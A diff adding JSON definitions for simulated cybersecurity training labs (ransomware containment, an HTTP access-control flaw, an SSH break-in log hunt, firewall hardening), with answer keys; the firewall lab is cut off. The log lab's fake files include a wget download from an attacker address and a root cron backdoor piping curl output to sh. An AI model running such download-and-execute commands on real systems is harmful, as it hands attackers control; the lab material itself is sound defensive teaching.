@@ -7325,6 +7325,1783 @@
    "pass_percent": 70
   }
  ],
+ "labs": [
+  {
+   "briefing": "At 03:40 the backup server reports files on **fs-01**, the file server of a small company (Brightwater Logistics), being renamed to `.locked` at about 200 a minute. The EDR shows an open TLS connection from fs-01 to `203.0.113.50:443`, and the encryptor was started by the service account `svc-backup` over SMB from the workstation `10.0.5.77`. The on-call manager has been paged.\n\nYou are the responder. Each decision is a technical action. After it you see what changed in the **incident state** and what the attacker does next. Several orders can finish the lab; some choices make a task impossible, and the lab tells you plainly when that happens and lets you start over.\n\n1. Contain the incident, keep the evidence, and recover the shares from a clean backup.\n2. Give your verdict on what the permanent fix should address, and cite the state that supports it.\n\nEverything is simulated, and all names and addresses are invented.",
+   "difficulty": 2,
+   "domain": "security-fundamentals",
+   "engine": "incident-response",
+   "estimated_minutes": 20,
+   "is_archived": 0,
+   "lesson": null,
+   "lock_version": 1,
+   "position": 5,
+   "provider": "simulated",
+   "scenario": {
+    "checkpoints": [
+     {
+      "id": "cut-off",
+      "kind": "outcome",
+      "title": "Cut the attacker off: fs-01 is isolated and svc-backup's sessions are revoked.",
+      "when": {
+       "access": "revoked",
+       "network": "isolated"
+      }
+     },
+     {
+      "id": "encryption-stopped",
+      "kind": "outcome",
+      "title": "The encrypting process is stopped.",
+      "when": {
+       "encryption": "stopped"
+      }
+     },
+     {
+      "id": "credentials-rotated",
+      "kind": "outcome",
+      "title": "svc-backup's credentials are rotated.",
+      "when": {
+       "credentials": "rotated"
+      }
+     },
+     {
+      "hint": "Memory and the connection table are lost when a host is powered off or rebuilt.",
+      "id": "evidence-kept",
+      "kind": "outcome",
+      "title": "A memory image and the connection table are preserved.",
+      "when": {
+       "evidence": "preserved"
+      }
+     },
+     {
+      "ending": true,
+      "id": "restored",
+      "kind": "outcome",
+      "title": "The file shares are restored from a clean backup.",
+      "when": {
+       "shares": "restored"
+      }
+     },
+     {
+      "answer": "fix-credentials",
+      "evidence": [
+       "credentials:rotated",
+       "access:revoked",
+       "network:isolated"
+      ],
+      "explanation": "The encryptor was started over SMB by svc-backup from a workstation, so the way in was a credential, not a flaw in fs-01. Containment ended the session and rotated the secret. The lasting fix is service-account hygiene: unique secrets that rotate, no logon from workstations, and SMB limited to the backup host.",
+      "id": "verdict",
+      "kind": "conclusion",
+      "max_cited": 4,
+      "min_cited": 2,
+      "options": [
+       {
+        "id": "patch-kernel",
+        "text": "A kernel exploit on fs-01: patch the kernel"
+       },
+       {
+        "id": "fix-credentials",
+        "text": "Service-account hygiene: unique, rotated secrets for svc-backup, no workstation logon and SMB limited to the backup host"
+       },
+       {
+        "id": "block-usb",
+        "text": "Removable media: disable USB storage on fs-01"
+       },
+       {
+        "id": "update-signatures",
+        "text": "Outdated signatures: update the antivirus definitions"
+       }
+      ],
+      "question": "What should the permanent fix address?",
+      "title": "Give your verdict on the permanent fix and cite the state that supports it."
+     }
+    ],
+    "nodes": [
+     {
+      "choices": [
+       {
+        "attacker": "While the capture runs (six minutes) the encryptor keeps working and the outbound connection stays open.",
+        "consequence": "The image and the connection table are copied to the forensic share.",
+        "effects": {
+         "evidence": "preserved"
+        },
+        "id": "capture-live",
+        "label": "Capture a memory image and the open-connection table from the running fs-01",
+        "next": "respond",
+        "requires": [
+         {
+          "evidence": "at-risk"
+         }
+        ],
+        "tradeoff": "Preserves volatile evidence that a shutdown or a rebuild destroys, but every minute spent here the host keeps encrypting and sending data. Do it when other steps can wait, or after the host is isolated."
+       },
+       {
+        "attacker": "Cut off from fs-01, the attacker uses svc-backup over SMB to reach fs-02 from the workstation.",
+        "consequence": "The outbound connection to 203.0.113.50 drops. The encryptor keeps running on local files.",
+        "effects": {
+         "network": "isolated"
+        },
+        "id": "isolate-port",
+        "label": "Disable fs-01's switch port, leaving the host powered on",
+        "next": "respond",
+        "requires": [
+         {
+          "network": "connected"
+         }
+        ],
+        "tradeoff": "Stops the transfer and the spread to other shares without losing memory. It does not stop the encryption already running locally, and it does not end the attacker's session elsewhere."
+       },
+       {
+        "attacker": "The attacker's session is still active and tries to start the encryptor again.",
+        "consequence": "File renames stop after 8,412 files.",
+        "effects": {
+         "encryption": "stopped"
+        },
+        "id": "kill-encryptor",
+        "label": "Stop the encrypting process through the EDR agent",
+        "next": "respond",
+        "requires": [
+         {
+          "encryption": "running"
+         }
+        ],
+        "tradeoff": "Stops further damage quickly and keeps the host running for imaging, but without ending the session or rotating the credential the attacker can launch it again."
+       },
+       {
+        "attacker": "The attacker's sessions on the workstation and on fs-02 are untouched.",
+        "consequence": "Encryption stops and the host drops off the network. Its memory is gone.",
+        "effects": {
+         "encryption": "stopped",
+         "evidence": "lost",
+         "network": "isolated",
+         "shares": "down"
+        },
+        "id": "power-off",
+        "label": "Power fs-01 off at once",
+        "next": "respond",
+        "requires": [
+         {
+          "evidence": "at-risk"
+         }
+        ],
+        "tradeoff": "The fastest way to stop the encryptor and the transfer, but it destroys the memory image, the connection table and the volatile logs that show how the attacker got in and what left. Isolating and capturing first costs minutes and keeps all of that."
+       },
+       {
+        "attacker": "The attacker still knows the password and tries to sign in again.",
+        "consequence": "The attacker's sessions on fs-02 and from the workstation end.",
+        "effects": {
+         "access": "revoked"
+        },
+        "id": "revoke-sessions",
+        "label": "Revoke svc-backup's Kerberos tickets and end its sessions on the domain controller and fs-02",
+        "next": "respond",
+        "requires": [
+         {
+          "access": "active"
+         }
+        ],
+        "tradeoff": "Ends live access, but the password still works, so the attacker can come back until the credential is rotated."
+       },
+       {
+        "attacker": "Sign-ins with the old password are refused.",
+        "consequence": "The old password stops working. The nightly backup job fails until the new secret is configured.",
+        "effects": {
+         "credentials": "rotated"
+        },
+        "id": "rotate-credentials",
+        "label": "Reset svc-backup's password and rotate its API keys",
+        "next": "respond",
+        "requires": [
+         {
+          "credentials": "compromised"
+         }
+        ],
+        "tradeoff": "Removes the attacker's way back in, at a measured cost: backups fail until the job is updated. Done without ending the sessions, the sessions that already exist stay alive."
+       },
+       {
+        "attacker": "No further activity from the attacker's known sessions.",
+        "consequence": "The shares are served again. Files written after 02:00, about 100 minutes of changes, are lost.",
+        "effects": {
+         "shares": "restored"
+        },
+        "id": "restore-clean",
+        "label": "Rebuild fs-01 from the golden image and restore the shares from the 02:00 backup",
+        "next": "done",
+        "requires": [
+         {
+          "access": "revoked",
+          "credentials": "rotated",
+          "encryption": "stopped",
+          "network": "isolated"
+         }
+        ],
+        "tradeoff": "Recovers the service once the cause is closed. Done earlier the restored data is encrypted again. The backup is 100 minutes old, which is the recovery point you accept. A rebuild also wipes memory, so any evidence still at risk is gone."
+       },
+       {
+        "attacker": "Within minutes the attacker's session, still valid, starts encrypting the restored files and the shares go down.",
+        "consequence": "The restore starts and the shares come up.",
+        "effects": {
+         "shares": "down"
+        },
+        "id": "restore-now",
+        "label": "Restore the shares from backup right away",
+        "next": "reinfected",
+        "requires": [
+         {
+          "access": "active"
+         },
+         {
+          "credentials": "compromised"
+         },
+         {
+          "network": "connected"
+         }
+        ],
+        "tradeoff": "Fast, but the attacker still has access, so the restore is encrypted again. A restore comes after containment."
+       }
+      ],
+      "event": "03:40. Files on fs-01 are being renamed to .locked at about 200 a minute. The EDR shows a TLS connection from fs-01 to 203.0.113.50:443 and the encryptor started by svc-backup over SMB from 10.0.5.77. The on-call manager has been paged.",
+      "id": "respond"
+     },
+     {
+      "ending": true,
+      "event": "Recovery is complete: the shares are served from the 02:00 backup.",
+      "id": "done"
+     },
+     {
+      "ending": true,
+      "event": "The restored shares were encrypted again and are down. The incident is back where it started, with less time.",
+      "id": "reinfected"
+     }
+    ],
+    "start": "respond",
+    "variables": [
+     {
+      "id": "network",
+      "initial": "connected",
+      "label": "fs-01 network",
+      "values": [
+       {
+        "id": "connected",
+        "label": "Connected"
+       },
+       {
+        "id": "isolated",
+        "label": "Isolated"
+       }
+      ]
+     },
+     {
+      "id": "encryption",
+      "initial": "running",
+      "label": "Encrypting process",
+      "values": [
+       {
+        "id": "running",
+        "label": "Running"
+       },
+       {
+        "id": "stopped",
+        "label": "Stopped"
+       }
+      ]
+     },
+     {
+      "id": "evidence",
+      "initial": "at-risk",
+      "label": "Volatile evidence",
+      "values": [
+       {
+        "id": "at-risk",
+        "label": "At risk"
+       },
+       {
+        "id": "preserved",
+        "label": "Preserved"
+       },
+       {
+        "id": "lost",
+        "label": "Lost"
+       }
+      ]
+     },
+     {
+      "id": "access",
+      "initial": "active",
+      "label": "Attacker's sessions",
+      "values": [
+       {
+        "id": "active",
+        "label": "Active"
+       },
+       {
+        "id": "revoked",
+        "label": "Revoked"
+       }
+      ]
+     },
+     {
+      "id": "credentials",
+      "initial": "compromised",
+      "label": "svc-backup credentials",
+      "values": [
+       {
+        "id": "compromised",
+        "label": "Compromised"
+       },
+       {
+        "id": "rotated",
+        "label": "Rotated"
+       }
+      ]
+     },
+     {
+      "id": "shares",
+      "initial": "up",
+      "label": "File shares",
+      "values": [
+       {
+        "id": "up",
+        "label": "Up, being encrypted"
+       },
+       {
+        "id": "down",
+        "label": "Down"
+       },
+       {
+        "id": "restored",
+        "label": "Restored from backup"
+       }
+      ]
+     }
+    ]
+   },
+   "scenario_version": 1,
+   "slug": "contain-a-ransomware-incident",
+   "solutions": {
+    "decoys": [
+     {
+      "actions": [
+       {
+        "choice": "power-off",
+        "type": "choose"
+       },
+       {
+        "choice": "revoke-sessions",
+        "type": "choose"
+       },
+       {
+        "choice": "rotate-credentials",
+        "type": "choose"
+       },
+       {
+        "choice": "restore-clean",
+        "type": "choose"
+       }
+      ],
+      "name": "Power off first"
+     },
+     {
+      "actions": [
+       {
+        "choice": "restore-now",
+        "type": "choose"
+       }
+      ],
+      "name": "Restore at once"
+     },
+     {
+      "actions": [
+       {
+        "choice": "isolate-port",
+        "type": "choose"
+       },
+       {
+        "choice": "kill-encryptor",
+        "type": "choose"
+       },
+       {
+        "choice": "revoke-sessions",
+        "type": "choose"
+       },
+       {
+        "choice": "rotate-credentials",
+        "type": "choose"
+       },
+       {
+        "choice": "restore-clean",
+        "type": "choose"
+       }
+      ],
+      "name": "Contain and restore without capturing"
+     }
+    ],
+    "solutions": [
+     {
+      "actions": [
+       {
+        "choice": "capture-live",
+        "type": "choose"
+       },
+       {
+        "choice": "isolate-port",
+        "type": "choose"
+       },
+       {
+        "choice": "kill-encryptor",
+        "type": "choose"
+       },
+       {
+        "choice": "revoke-sessions",
+        "type": "choose"
+       },
+       {
+        "choice": "rotate-credentials",
+        "type": "choose"
+       },
+       {
+        "choice": "restore-clean",
+        "type": "choose"
+       },
+       {
+        "checkpoint": "verdict",
+        "cited": [
+         "credentials:rotated",
+         "access:revoked"
+        ],
+        "option": "fix-credentials",
+        "type": "conclude"
+       }
+      ],
+      "name": "Capture first, then contain, rotate and restore"
+     },
+     {
+      "actions": [
+       {
+        "choice": "isolate-port",
+        "type": "choose"
+       },
+       {
+        "choice": "kill-encryptor",
+        "type": "choose"
+       },
+       {
+        "choice": "capture-live",
+        "type": "choose"
+       },
+       {
+        "choice": "rotate-credentials",
+        "type": "choose"
+       },
+       {
+        "choice": "revoke-sessions",
+        "type": "choose"
+       },
+       {
+        "choice": "restore-clean",
+        "type": "choose"
+       },
+       {
+        "checkpoint": "verdict",
+        "cited": [
+         "network:isolated",
+         "credentials:rotated"
+        ],
+        "option": "fix-credentials",
+        "type": "conclude"
+       }
+      ],
+      "name": "Isolate and stop first, capture after, rotate before revoking"
+     }
+    ]
+   },
+   "status": "published",
+   "summary": "Ransomware is encrypting a file server. Choose the technical response: isolate, capture, stop, revoke, rotate and restore, in an order that keeps the evidence and the recovery.",
+   "title": "Contain a ransomware incident",
+   "updated_by": null
+  },
+  {
+   "briefing": "You have an account at **Mini Shop**, a small online store, and you are allowed to test it. Below are the requests your browser made when you signed in and opened your order. Read the headers, then send your own requests with your session cookie and see how the shop answers.\n\nEverything here is simulated: requests go to a practice copy of the shop inside this lab, never to the internet. Only ever test sites you have permission to test.",
+   "difficulty": 2,
+   "domain": "web-security",
+   "engine": "http-inspector",
+   "estimated_minutes": 25,
+   "is_archived": 0,
+   "lesson": "http-essentials",
+   "lock_version": 1,
+   "position": 3,
+   "provider": "simulated",
+   "scenario": {
+    "app": {
+     "name": "Mini Shop",
+     "origin": "https://shop.example"
+    },
+    "captured": [
+     {
+      "request": {
+       "body": "email=you%40shop.example\u0026password=********",
+       "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+       },
+       "method": "POST",
+       "path": "/login"
+      },
+      "response": {
+       "body": "",
+       "headers": {
+        "Location": "/account",
+        "Server": "Apache/2.4.49 (Unix)",
+        "Set-Cookie": "session=u-4821-7f3a9c; Path=/; Secure; SameSite=Lax"
+       },
+       "status": 302
+      }
+     },
+     {
+      "request": {
+       "body": "",
+       "headers": {
+        "Accept": "application/json",
+        "Cookie": "session=u-4821-7f3a9c"
+       },
+       "method": "GET",
+       "path": "/api/orders/1001"
+      },
+      "response": {
+       "body": "{\"id\":1001,\"customer\":\"you@shop.example\",\"total\":\"24.90\",\"items\":[\"USB-C cable\",\"Laptop stand\"]}",
+       "headers": {
+        "Content-Type": "application/json",
+        "Server": "Apache/2.4.49 (Unix)"
+       },
+       "status": 200
+      }
+     }
+    ],
+    "checkpoints": [
+     {
+      "answers": [
+       "HttpOnly",
+       "Http-Only",
+       "Http Only"
+      ],
+      "hint": "Compare the Set-Cookie header on the login response with the cookie attributes from the lesson.",
+      "id": "missing-flag",
+      "kind": "answer",
+      "title": "Which attribute is missing from the session cookie, so scripts on the page could read it?"
+     },
+     {
+      "answers": [
+       "Apache/2.4.49",
+       "Apache 2.4.49",
+       "Apache/2.4.49 (Unix)",
+       "2.4.49"
+      ],
+      "id": "server-version",
+      "kind": "answer",
+      "title": "Which web server software and version does the shop reveal in its responses?"
+     },
+     {
+      "hint": "Your order is /api/orders/1001. What does the shop do if you change the number?",
+      "id": "other-order",
+      "kind": "request",
+      "route": "order-1002",
+      "title": "With your own session, fetch an order that is not yours."
+     },
+     {
+      "answers": [
+       "minh.tran@shop.example"
+      ],
+      "id": "whose-order",
+      "kind": "answer",
+      "title": "Whose order is 1002? Give the customer's email address."
+     }
+    ],
+    "not_found": {
+     "body": "Not Found",
+     "headers": {
+      "Content-Type": "text/plain"
+     },
+     "status": 404
+    },
+    "routes": [
+     {
+      "cookie": {
+       "name": "session",
+       "value": "u-4821-7f3a9c"
+      },
+      "id": "own-order",
+      "method": "GET",
+      "path": "/api/orders/1001",
+      "response": {
+       "body": "{\"id\":1001,\"customer\":\"you@shop.example\",\"total\":\"24.90\",\"items\":[\"USB-C cable\",\"Laptop stand\"]}",
+       "headers": {
+        "Content-Type": "application/json"
+       },
+       "status": 200
+      }
+     },
+     {
+      "cookie": {
+       "name": "session",
+       "value": "u-4821-7f3a9c"
+      },
+      "id": "order-1002",
+      "method": "GET",
+      "path": "/api/orders/1002",
+      "response": {
+       "body": "{\"id\":1002,\"customer\":\"minh.tran@shop.example\",\"total\":\"310.00\",\"address\":\"12 Le Loi, District 1\",\"items\":[\"Mechanical keyboard\",\"27-inch monitor\"]}",
+       "headers": {
+        "Content-Type": "application/json"
+       },
+       "status": 200
+      }
+     },
+     {
+      "cookie": {
+       "name": "session",
+       "value": "u-4821-7f3a9c"
+      },
+      "id": "order-1003",
+      "method": "GET",
+      "path": "/api/orders/1003",
+      "response": {
+       "body": "{\"id\":1003,\"customer\":\"thao.le@shop.example\",\"total\":\"58.40\",\"items\":[\"Webcam\"]}",
+       "headers": {
+        "Content-Type": "application/json"
+       },
+       "status": 200
+      }
+     },
+     {
+      "cookie": {
+       "name": "session",
+       "value": "u-4821-7f3a9c"
+      },
+      "id": "my-orders",
+      "method": "GET",
+      "path": "/api/orders",
+      "response": {
+       "body": "[{\"id\":1001,\"total\":\"24.90\"}]",
+       "headers": {
+        "Content-Type": "application/json"
+       },
+       "status": 200
+      }
+     },
+     {
+      "cookie": {
+       "name": "session",
+       "value": "u-4821-7f3a9c"
+      },
+      "id": "account",
+      "method": "GET",
+      "path": "/account",
+      "response": {
+       "body": "\u003ch1\u003eYour account\u003c/h1\u003e\u003cp\u003eSigned in as you@shop.example\u003c/p\u003e",
+       "headers": {
+        "Content-Type": "text/html"
+       },
+       "status": 200
+      }
+     },
+     {
+      "id": "admin",
+      "method": "GET",
+      "path": "/admin",
+      "response": {
+       "body": "Forbidden",
+       "headers": {
+        "Content-Type": "text/plain"
+       },
+       "status": 403
+      }
+     }
+    ],
+    "session": {
+     "name": "session",
+     "value": "u-4821-7f3a9c"
+    }
+   },
+   "scenario_version": 1,
+   "slug": "inspect-a-shop-session",
+   "solutions": {
+    "decoys": [
+     {
+      "actions": [
+       {
+        "request": {
+         "cookies": {
+          "session": "u-4821-7f3a9c"
+         },
+         "method": "GET",
+         "path": "/api/orders/1001"
+        },
+        "type": "send"
+       },
+       {
+        "checkpoint": "missing-flag",
+        "type": "answer",
+        "value": "HttpOnly"
+       },
+       {
+        "checkpoint": "server-version",
+        "type": "answer",
+        "value": "Apache/2.4.49"
+       }
+      ],
+      "name": "Only look at your own order"
+     }
+    ],
+    "solutions": [
+     {
+      "actions": [
+       {
+        "request": {
+         "cookies": {
+          "session": "u-4821-7f3a9c"
+         },
+         "method": "GET",
+         "path": "/api/orders/1001"
+        },
+        "type": "send"
+       },
+       {
+        "request": {
+         "cookies": {
+          "session": "u-4821-7f3a9c"
+         },
+         "method": "GET",
+         "path": "/api/orders/1002"
+        },
+        "type": "send"
+       },
+       {
+        "checkpoint": "missing-flag",
+        "type": "answer",
+        "value": "HttpOnly"
+       },
+       {
+        "checkpoint": "server-version",
+        "type": "answer",
+        "value": "Apache/2.4.49"
+       },
+       {
+        "checkpoint": "whose-order",
+        "type": "answer",
+        "value": "minh.tran@shop.example"
+       }
+      ],
+      "name": "Read the exchanges, then try the next order number"
+     }
+    ]
+   },
+   "status": "published",
+   "summary": "Read recorded HTTP traffic, spot what the responses give away, and replay a request to find a broken access check.",
+   "title": "Inspect an online shop's session",
+   "updated_by": null
+  },
+  {
+   "briefing": "The web team noticed a burst of failed SSH logins on **web-01** overnight, followed by one that succeeded. You have a read-only shell on the server. Work out who got in, from where, and what they changed.\n\nStart with `cat notes.txt`. The commands you know from the lesson work here: `ls`, `cd`, `cat`, `grep`, `wc`, `sort`, `uniq`, `cut`, `head`, `tail` and `find`, and `|` passes one command's output to the next. Type `help` for the full list.\n\nEverything here is simulated: nothing you type runs on a real system.",
+   "difficulty": 1,
+   "domain": "linux",
+   "engine": "linux-shell",
+   "estimated_minutes": 25,
+   "is_archived": 0,
+   "lesson": "linux-logs",
+   "lock_version": 1,
+   "position": 1,
+   "provider": "simulated",
+   "scenario": {
+    "checkpoints": [
+     {
+      "hint": "Try cd /var/log, then ls, then cat or head on the file.",
+      "id": "read-auth-log",
+      "kind": "read",
+      "path": "/var/log/auth.log",
+      "title": "Open the authentication log, /var/log/auth.log."
+     },
+     {
+      "answers": [
+       "203.0.113.77"
+      ],
+      "hint": "grep \"Accepted\" shows every successful login. Which source also appears in the failures?",
+      "id": "attacker-ip",
+      "kind": "answer",
+      "title": "Which IP address made the failed attempts and then logged in?"
+     },
+     {
+      "answers": [
+       "deploy"
+      ],
+      "hint": "Read the \"Accepted password for …\" line for that address.",
+      "id": "account",
+      "kind": "answer",
+      "title": "Which account did the attacker log in as?"
+     },
+     {
+      "answers": [
+       "24"
+      ],
+      "hint": "Chain two filters: grep the address, pipe into grep -c \"Failed password\".",
+      "id": "failure-count",
+      "kind": "answer",
+      "title": "How many failed password attempts came from that address?"
+     },
+     {
+      "answers": [
+       "/tmp/.cache/update.sh"
+      ],
+      "hint": "The attacker edited root's crontab. Look for what CRON started afterwards in /var/log/syslog.",
+      "id": "backdoor",
+      "kind": "answer",
+      "title": "Which file did the attacker schedule to run? Give its full path."
+     }
+    ],
+    "cwd": "/home/analyst",
+    "dirs": [
+     "/home/mai",
+     "/root"
+    ],
+    "files": {
+     "/etc/hostname": "web-01\n",
+     "/etc/passwd": "root:x:0:0:root:/root:/bin/bash\ndeploy:x:1001:1001:Deploy user:/home/deploy:/bin/bash\nmai:x:1002:1002:Mai Nguyen:/home/mai:/bin/bash\nanalyst:x:1000:1000:Analyst:/home/analyst:/bin/bash\n",
+     "/home/analyst/notes.txt": "Ticket SEC-142\nA burst of failed SSH logins hit web-01 overnight, then one succeeded.\nFind out who got in, from where, and what they did.\nThe logs are under /var/log.\n",
+     "/home/deploy/.bash_history": "ls -la\nwget http://203.0.113.77/update.sh -O /tmp/.cache/update.sh\nchmod +x /tmp/.cache/update.sh\nsudo crontab -e\nhistory -c\n",
+     "/tmp/.cache/update.sh": "#!/bin/sh\n# runs every five minutes from root's crontab\ncurl -s http://203.0.113.77/task | sh\n",
+     "/var/log/auth.log": "Nov 20 02:41:37 web-01 sshd[2301]: Failed password for invalid user admin from 203.0.113.77 port 40112 ssh2\nNov 20 02:42:14 web-01 sshd[2302]: Failed password for root from 203.0.113.77 port 40115 ssh2\nNov 20 02:42:51 web-01 sshd[2303]: Failed password for invalid user test from 203.0.113.77 port 40118 ssh2\nNov 20 02:43:28 web-01 sshd[2304]: Failed password for invalid user oracle from 203.0.113.77 port 40121 ssh2\nNov 20 02:44:05 web-01 sshd[2305]: Failed password for invalid user admin from 203.0.113.77 port 40124 ssh2\nNov 20 02:44:42 web-01 sshd[2306]: Failed password for invalid user ubuntu from 203.0.113.77 port 40127 ssh2\nNov 20 02:45:19 web-01 sshd[2307]: Failed password for deploy from 203.0.113.77 port 40130 ssh2\nNov 20 02:45:56 web-01 sshd[2308]: Failed password for root from 203.0.113.77 port 40133 ssh2\nNov 20 02:46:33 web-01 sshd[2309]: Failed password for invalid user git from 203.0.113.77 port 40136 ssh2\nNov 20 02:47:10 web-01 sshd[2310]: Failed password for deploy from 203.0.113.77 port 40139 ssh2\nNov 20 02:47:10 web-01 sshd[2330]: Failed password for mai from 198.51.100.23 port 52011 ssh2\nNov 20 02:47:10 web-01 sshd[2331]: Accepted password for mai from 198.51.100.23 port 52014 ssh2\nNov 20 02:47:47 web-01 sshd[2311]: Failed password for invalid user admin from 203.0.113.77 port 40142 ssh2\nNov 20 02:48:24 web-01 sshd[2312]: Failed password for invalid user postgres from 203.0.113.77 port 40145 ssh2\nNov 20 02:49:01 web-01 sshd[2313]: Failed password for deploy from 203.0.113.77 port 40148 ssh2\nNov 20 02:49:38 web-01 sshd[2314]: Failed password for root from 203.0.113.77 port 40151 ssh2\nNov 20 02:50:15 web-01 sshd[2315]: Failed password for invalid user test from 203.0.113.77 port 40154 ssh2\nNov 20 02:50:52 web-01 sshd[2316]: Failed password for deploy from 203.0.113.77 port 40157 ssh2\nNov 20 02:51:29 web-01 sshd[2317]: Failed password for invalid user jenkins from 203.0.113.77 port 40160 ssh2\nNov 20 02:52:06 web-01 sshd[2318]: Failed password for invalid user admin from 203.0.113.77 port 40163 ssh2\nNov 20 02:52:43 web-01 sshd[2319]: Failed password for deploy from 203.0.113.77 port 40166 ssh2\nNov 20 02:53:20 web-01 sshd[2320]: Failed password for root from 203.0.113.77 port 40169 ssh2\nNov 20 02:53:57 web-01 sshd[2321]: Failed password for invalid user ftp from 203.0.113.77 port 40172 ssh2\nNov 20 02:54:34 web-01 sshd[2322]: Failed password for deploy from 203.0.113.77 port 40175 ssh2\nNov 20 02:55:11 web-01 sshd[2323]: Failed password for invalid user admin from 203.0.113.77 port 40178 ssh2\nNov 20 02:55:48 web-01 sshd[2324]: Failed password for deploy from 203.0.113.77 port 40181 ssh2\nNov 20 02:56:29 web-01 sshd[2412]: Accepted password for deploy from 203.0.113.77 port 51544 ssh2\nNov 20 02:56:41 web-01 sshd[2412]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)\nNov 20 02:58:16 web-01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/crontab -e\nNov 20 03:02:16 web-01 sshd[2412]: pam_unix(sshd:session): session closed for user deploy\n",
+     "/var/log/syslog": "Nov 20 02:30:01 web-01 CRON[2201]: (root) CMD (/usr/lib/php/sessionclean)\nNov 20 02:58:31 web-01 crontab[2420]: (root) REPLACE (root)\nNov 20 03:00:01 web-01 CRON[2431]: (root) CMD (/usr/lib/php/sessionclean)\nNov 20 03:00:01 web-01 CRON[2432]: (root) CMD (/tmp/.cache/update.sh)\nNov 20 03:05:01 web-01 CRON[2447]: (root) CMD (/tmp/.cache/update.sh)\nNov 20 03:10:01 web-01 CRON[2459]: (root) CMD (/tmp/.cache/update.sh)\n"
+    },
+    "home": "/home/analyst",
+    "hostname": "web-01",
+    "user": "analyst"
+   },
+   "scenario_version": 1,
+   "slug": "investigate-a-suspicious-login",
+   "solutions": {
+    "decoys": [
+     {
+      "actions": [
+       {
+        "checkpoint": "attacker-ip",
+        "type": "answer",
+        "value": "203.0.113.77"
+       },
+       {
+        "checkpoint": "account",
+        "type": "answer",
+        "value": "deploy"
+       },
+       {
+        "checkpoint": "failure-count",
+        "type": "answer",
+        "value": "24"
+       },
+       {
+        "checkpoint": "backdoor",
+        "type": "answer",
+        "value": "/tmp/.cache/update.sh"
+       }
+      ],
+      "name": "Answer without opening the log"
+     }
+    ],
+    "solutions": [
+     {
+      "actions": [
+       {
+        "command": "cat notes.txt",
+        "type": "command"
+       },
+       {
+        "command": "cat /var/log/auth.log",
+        "type": "command"
+       },
+       {
+        "command": "grep Accepted /var/log/auth.log",
+        "type": "command"
+       },
+       {
+        "command": "grep 203.0.113.77 /var/log/auth.log | grep -c Failed",
+        "type": "command"
+       },
+       {
+        "command": "cat /var/log/syslog",
+        "type": "command"
+       },
+       {
+        "checkpoint": "attacker-ip",
+        "type": "answer",
+        "value": "203.0.113.77"
+       },
+       {
+        "checkpoint": "account",
+        "type": "answer",
+        "value": "deploy"
+       },
+       {
+        "checkpoint": "failure-count",
+        "type": "answer",
+        "value": "24"
+       },
+       {
+        "checkpoint": "backdoor",
+        "type": "answer",
+        "value": "/tmp/.cache/update.sh"
+       }
+      ],
+      "name": "Read the log, then answer"
+     }
+    ]
+   },
+   "status": "published",
+   "summary": "Read a server's logs from the shell to find who broke in overnight, from where, and what they left behind.",
+   "title": "Investigate a suspicious login",
+   "updated_by": null
+  },
+  {
+   "briefing": "**web-01** (10.0.20.10) runs the public website. Its firewall allows far too much: anyone can reach SSH, and everything not listed is allowed by default.\n\nRewrite the rules so the server does its job and nothing more. Rules are checked from the top; the first rule that matches a packet decides, and the default policy handles anything no rule matches. Use **Test a packet** to check your rules before you rely on them. The admin network is 10.0.10.0/24.\n\nEverything here is simulated: no traffic is sent anywhere.",
+   "difficulty": 2,
+   "domain": "system-administration",
+   "engine": "firewall-rules",
+   "estimated_minutes": 20,
+   "is_archived": 0,
+   "lesson": "hardening-basics",
+   "lock_version": 1,
+   "position": 2,
+   "provider": "simulated",
+   "scenario": {
+    "checkpoints": [
+     {
+      "id": "https-open",
+      "kind": "traffic",
+      "packets": [
+       {
+        "expect": "allow",
+        "port": 443,
+        "proto": "tcp",
+        "source": "198.51.100.7"
+       },
+       {
+        "expect": "allow",
+        "port": 443,
+        "proto": "tcp",
+        "source": "10.0.10.25"
+       }
+      ],
+      "title": "Visitors anywhere can reach the website over HTTPS (TCP 443)."
+     },
+     {
+      "id": "http-redirect",
+      "kind": "traffic",
+      "packets": [
+       {
+        "expect": "allow",
+        "port": 80,
+        "proto": "tcp",
+        "source": "203.0.113.9"
+       }
+      ],
+      "title": "Plain HTTP (TCP 80) still answers, so it can send visitors to HTTPS."
+     },
+     {
+      "hint": "An allow rule for the admin network has to come before anything that would refuse SSH.",
+      "id": "ssh-admins-only",
+      "kind": "traffic",
+      "packets": [
+       {
+        "expect": "allow",
+        "port": 22,
+        "proto": "tcp",
+        "source": "10.0.10.25"
+       },
+       {
+        "expect": "deny",
+        "port": 22,
+        "proto": "tcp",
+        "source": "203.0.113.50"
+       },
+       {
+        "expect": "deny",
+        "port": 22,
+        "proto": "tcp",
+        "source": "10.0.20.30"
+       }
+      ],
+      "title": "SSH (TCP 22) works from the admin network 10.0.10.0/24 and nowhere else."
+     },
+     {
+      "hint": "Think about what happens to a packet that no rule matches.",
+      "id": "rest-refused",
+      "kind": "traffic",
+      "packets": [
+       {
+        "expect": "deny",
+        "port": 3306,
+        "proto": "tcp",
+        "source": "203.0.113.9"
+       },
+       {
+        "expect": "deny",
+        "port": 161,
+        "proto": "udp",
+        "source": "10.0.10.25"
+       },
+       {
+        "expect": "deny",
+        "port": 8080,
+        "proto": "tcp",
+        "source": "10.0.10.25"
+       }
+      ],
+      "title": "Everything else is refused, including the database port and services on the admin network."
+     },
+     {
+      "answers": [
+       "deny",
+       "default deny",
+       "deny all",
+       "block",
+       "drop"
+      ],
+      "id": "default-policy",
+      "kind": "answer",
+      "title": "In one word: what default policy should a server's inbound firewall use?"
+     }
+    ],
+    "default": "allow",
+    "rules": [
+     {
+      "action": "allow",
+      "port": 22,
+      "proto": "tcp",
+      "source": "any"
+     },
+     {
+      "action": "allow",
+      "port": 80,
+      "proto": "tcp",
+      "source": "any"
+     }
+    ],
+    "server": {
+     "ip": "10.0.20.10",
+     "name": "web-01"
+    }
+   },
+   "scenario_version": 1,
+   "slug": "lock-down-a-web-server",
+   "solutions": {
+    "decoys": [
+     {
+      "actions": [
+       {
+        "policy": "deny",
+        "type": "set_default"
+       },
+       {
+        "checkpoint": "default-policy",
+        "type": "answer",
+        "value": "deny"
+       }
+      ],
+      "name": "Deny by default and forget HTTPS and SSH for admins"
+     }
+    ],
+    "solutions": [
+     {
+      "actions": [
+       {
+        "policy": "deny",
+        "type": "set_default"
+       },
+       {
+        "index": 0,
+        "type": "remove_rule"
+       },
+       {
+        "rule": {
+         "action": "allow",
+         "port": 443,
